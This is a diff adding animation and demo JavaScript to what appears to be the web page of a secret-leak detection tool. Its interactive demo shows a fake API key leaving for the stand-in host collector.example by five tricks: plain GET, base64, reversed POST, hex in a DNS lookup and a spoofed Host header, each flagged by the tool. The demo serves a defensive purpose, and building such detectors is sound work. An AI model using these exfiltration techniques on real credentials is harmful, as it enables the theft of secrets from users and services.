+ if(drop>0){const w=(aW<560?125:150)*z,h=120*z,ny=mix(-h*1.6,my-h*.62,drop)-lift*my*.52;k.strokeStyle='#fff1e2';k.lineWidth=5*z;k.beginPath();k.moveTo(nx,0);k.lineTo(nx,ny);k.moveTo(nx-w,ny+h*.1);k.quadraticCurveTo(nx,ny-h*.35,nx+w,ny+h*.1);k.stroke();k.lineWidth=1.6;k.beginPath();for(let i=0;i<=10;i++){const u=i/5-1;k.moveTo(nx+u*w,ny+h*.1-(1-u*u)*h*.21);k.quadraticCurveTo(nx+u*w*1.02,ny+h*.9,nx+u*w*.35,ny+h*1.35)}for(let j=1;j<6;j++){const q=j/6,ww=w*(1-q*q*.62);k.moveTo(nx-ww,ny+h*(.1+q*1.2));k.quadraticCurveTo(nx,ny+h*(.1+q*1.32),nx+ww,ny+h*(.1+q*1.2))}k.stroke()}}
+new IntersectionObserver(e=>{aOn=e[0].isIntersecting;if(aOn&&!still&&!ac.seen){ac.seen=1;go(1)}if(still)aqua(9)},{threshold:.4}).observe(ac);
+// a net with one hole
+const nc=$('#net'),ng=nc.getContext('2d');let nW,nH;const nSize=()=>{[nW,nH]=fit(nc,ng)};nSize();
+function netting(t){const k=ng,u=nW/440;k.clearRect(0,0,nW,nH);k.save();k.scale(u,u);const hole=(x,y)=>Math.hypot(x-262,y-226)<78,at=(i,j)=>[30+i*38+Math.sin(t*1.2+j*.6)*(j*.9),60+j*36+Math.sin(i/10*3.14)*46+Math.sin(t+i*.7)*4];
+ k.strokeStyle='#0a8a8f';k.lineWidth=5;k.lineCap='round';k.beginPath();for(let i=0;i<=10;i++)for(let j=0;j<=8;j++){const p=at(i,j);for(const [a,b] of [[i+1,j],[i,j+1]])if(a<=10&&b<=8){const q=at(a,b);if(!hole((p[0]+q[0])/2,(p[1]+q[1])/2)){k.moveTo(...p);k.lineTo(...q)}}}k.stroke();
+ k.strokeStyle='#06222b';k.lineWidth=11;k.beginPath();for(let i=0;i<=10;i++)k[i?'lineTo':'moveTo'](...at(i,0));k.stroke();for(let i=0;i<=10;i+=2)path('#ff5b3a',()=>k.arc(...at(i,0),13,0,7),k);
+ for(let i=0;i<3;i++){const q=still?.5+i*.16:(t*.13+i/3)%1,x=mix(-60,500,q),y=226+Math.sin(q*6.28+i)*46*(1-Math.exp(-((x-262)**2)/5000));smallFish(x,y,1.05-i*.14,1,['#ff3d8b','#ff8a5c','#0a8a8f'][i],t+i,k)}k.restore()}
+new IntersectionObserver(e=>{nOn=e[0].isIntersecting;if(still)netting(2)}).observe(nc);
+// a report types itself
+const L=['$ sayli test ./leak-base64\n','\n','LEAK',"  leak-base64\n  a fake key went somewhere it should not\n  [leak] RESEND_API_KEY -> collector.example (GET address, base64)\n         official host is resend.com"],te=$('#term');
+const type=n=>{te.textContent='';let m=n;for(const x of L){const c=x.slice(0,Math.max(0,m));m-=x.length;if(x==='LEAK'){const b=document.createElement('b');b.textContent=c;te.append(b)}else te.append(c)}};type(1e4);
+if(!still)new IntersectionObserver((e,o)=>{if(!e[0].isIntersecting)return;o.disconnect();const t0=performance.now(),k=n=>{const c=(n-t0)/11;type(c);if(c<260)requestAnimationFrame(k)};requestAnimationFrame(k)},{threshold:.5}).observe(te);
+$('#copy').onclick=async e=>{try{await navigator.clipboard.writeText($('#get code').textContent);e.target.textContent='Copied'}catch{getSelection().selectAllChildren($('#get code'));e.target.textContent='Selected, now copy'}setTimeout(()=>e.target.textContent='Copy commands',1800)};
+// sneak a key out
+const A='abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789',K='re_FAKE'+[...crypto.getRandomValues(new Uint8Array(20))].map(n=>A[n%62]).join('');
+const hex=[...K].map(c=>c.charCodeAt(0).toString(16)).join(''),T=[
+['Send it as is','https://collector.example/?k=',K,'','GET address, plain','collector.example','official host is resend.com'],
+['Base64','https://collector.example/?d=',btoa(K),'','GET address, base64','collector.example','official host is resend.com'],
+['Backwards','POST collector.example  ',[...K].reverse().join(''),'','POST body, reversed','collector.example','official host is resend.com'],
+['Hide it in DNS','lookup ',hex.slice(0,30)+'.'+hex.slice(30),'.collector.example','DNS lookup, hex','collector.example','key hidden in a host name'],
+['Fake the host name','Host: api.resend.com  key: ',K,'','GET header, plain','collector.example','the connection went to the name that was looked up']];
+let run=0;const wire=$('#wire'),out=$('#catch'),btns=T.map((x,i)=>{const b=document.createElement('button');b.type='button';b.id='trick'+i;b.textContent=x[0];b.onclick=()=>go(i);$('#tricks').append(b);return b});
+function go(i){trick=i;tT=0;if(still)aqua(9);const id=++run,[,a,k,z,how,where,why]=T[i],t0=performance.now();btns.forEach((b,n)=>b.setAttribute('aria-pressed',n===i));out.textContent='Watching…';
+ const f=now=>{if(id!==run)return;const q=still?1:clamp((now-t0)/1900),n=Math.floor(k.length*q),m=document.createElement('i');m.textContent=[...k].map((c,j)=>j<n?c:A[Math.random()*62|0]).join('');wire.replaceChildren(a,m,z);
+  if(q<1)requestAnimationFrame(f);else{const b=document.createElement('b');b.textContent='[leak] ';out.replaceChildren(b,'RESEND_API_KEY → '+where+' ('+how+'). '+why[0].toUpperCase()+why.slice(1)+'.')}};requestAnimationFrame(f)}
+go(1);
+}</script></body></html>
